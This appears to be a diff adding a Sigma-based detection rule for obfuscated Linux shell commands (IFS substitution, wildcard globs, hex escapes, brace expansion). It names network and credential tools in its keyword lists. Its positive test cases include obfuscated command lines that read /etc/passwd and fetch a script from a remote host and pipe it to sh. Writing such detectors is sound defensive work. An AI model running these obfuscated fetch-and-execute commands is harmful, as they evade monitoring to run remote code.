@@ -1,0 +1,125 @@
+id: linux_bash_syntax_evasion_obfuscation
+name: Linux Bash Syntax Obfuscation (${IFS}, Wildcard Glob, ANSI-C Hex & Brace Exec)
+category: cmd_obfuscation
+stage: defense_evasion
+summary: High-confidence Linux shell syntax obfuscation used to bypass WAFs and string-based EDR rules, including ${IFS}/$IFS space substitution, wildcard-glob binary invocation (/???/??t), ANSI-C hex command escaping ($'\x...'), and brace-expansion spaceless command execution ({curl,-s,...}).
+homepage: https://attack.mitre.org/techniques/T1027/010/
+platform: linux
+severity: high
+confidence: official
+dc_action: alert
+office_action: hunting
+no_ioc_reason: Pure shell syntax obfuscation techniques executed via standard /bin/sh or /bin/bash; cannot be represented as single CSV tokens without multi-condition context checks to exclude normal IFS= assignments.
+tags:
+- obfuscation
+- waf-bypass
+- defense-evasion
+- bash
+- linux
+- behavioral-sigma
+first_seen: '2026-12-17'
+last_verified: '2026-12-17'
+indicators: {}
+sigma_rules:
+- filename: proc_creation_lnx_bash_syntax_evasion_obfuscation.yml
+  bucket: linux/process_creation
+  direction: host
+  dc_action: alert
+  office_action: hunting
+  linked_entities: []
+  title: Linux Bash Syntax Obfuscation via IFS Substitution, Wildcard Globs, Hex ANSI-C or Brace Exec
+  id: 8c5e2b74-1a90-4f38-9d26-5b1e8c4a7f92
+  status: test
+  description: >-
+    Detects high-confidence Bash/sh command-line obfuscation patterns engineered to
+    bypass WAF and EDR string matching: (1) ${IFS}/$IFS space-replacement combined
+    with execution/download/credential commands (excluding normal IFS= assignments);
+    (2) wildcard glob binary paths (/???/bin/, /???/??t, /bin/???); (3) ANSI-C hex
+    escaped strings ($'\x...) inside shell/eval commands; and (4) Bash brace-expansion
+    spaceless invocation ({curl,..., {wget,..., {bash,..., {cat,...).
+  references:
+  - https://attack.mitre.org/techniques/T1027/010/
+  - https://book.hacktricks.wiki/en/linux-hardening/bypass-bash-restrictions/
+  author: Delta Threat Intelligence
+  date: '2026-12-17'
+  modified: '2026-12-17'
+  tags:
+  - attack.defense_evasion
+  - attack.execution
+  - attack.t1027.010
+  - attack.t1059.004
+  logsource:
+    category: process_creation
+    product: linux
+  detection:
+    selection_ifs_var:
+      CommandLine|contains:
+      - '${IFS}'
+      - '$IFS$'
+      - '$IFS/'
+      - '$IFS-'
+    selection_ifs_cmd:
+      CommandLine|contains:
+      - 'curl'
+      - 'wget'
+      - 'bash'
+      - 'sh'
+      - 'python'
+      - 'perl'
+      - 'base64'
+      - 'eval'
+      - 'chmod'
+      - '/etc/passwd'
+      - '/etc/shadow'
+    selection_glob_bin:
+      CommandLine|contains:
+      - '/???/bin/'
+      - '/???/??t '
+      - '/???/s??n/'
+      - '/bin/??? '
+      - '/bin/b?sh'
+      - '/?in/ba'
+    selection_shell_img:
+      Image|endswith:
+      - '/sh'
+      - '/bash'
+      - '/dash'
+      - '/zsh'
+    selection_ansic_hex:
+      CommandLine|contains:
+      - "$'\\x"
+    selection_brace_exec:
+      CommandLine|contains:
+      - '{curl,'
+      - '{wget,'
+      - '{bash,'
+      - '{sh,'
+      - '{cat,'
+      - '{nc,'
+      - '{ncat,'
+      - '{python,'
+      - '{python3,'
+      - '{base64,'
+    condition: (selection_ifs_var and selection_ifs_cmd) or selection_glob_bin or (selection_shell_img and selection_ansic_hex) or selection_brace_exec
+  falsepositives:
+  - Security testing / CTF exercises or extremely rare legacy shell scripts referencing ${IFS} directly inside command arguments.
+  level: high
+  tests:
+    positive:
+    - Image: /bin/bash
+      CommandLine: 'bash -c "cat${IFS}/etc/passwd"'
+    - Image: /bin/bash
+      CommandLine: 'bash -c "curl$IFS-s${IFS}http://10.0.0.5/p.sh|sh"'
+    - Image: /bin/sh
+      CommandLine: 'sh -c "/???/??t /???/p??swd"'
+    - Image: /bin/bash
+      CommandLine: 'bash -c "$''\x63\x75\x72\x6c'' http://10.0.0.5/a | sh"'
+    - Image: /bin/bash
+      CommandLine: 'bash -c "{curl,-fsSL,http://10.0.0.5/a.sh}|{bash}"'
+    negative:
+    - Image: /bin/bash
+      CommandLine: 'bash -c "while IFS= read -r line; do echo \"$line\"; done < /opt/app/list.txt"'
+    - Image: /bin/bash
+      CommandLine: 'bash -c "IFS=$''\n'' read -r -a arr <<< \"a\nb\""'
+    - Image: /bin/bash
+      CommandLine: 'bash -c "cp /opt/app/{a,b}.conf /tmp/"'
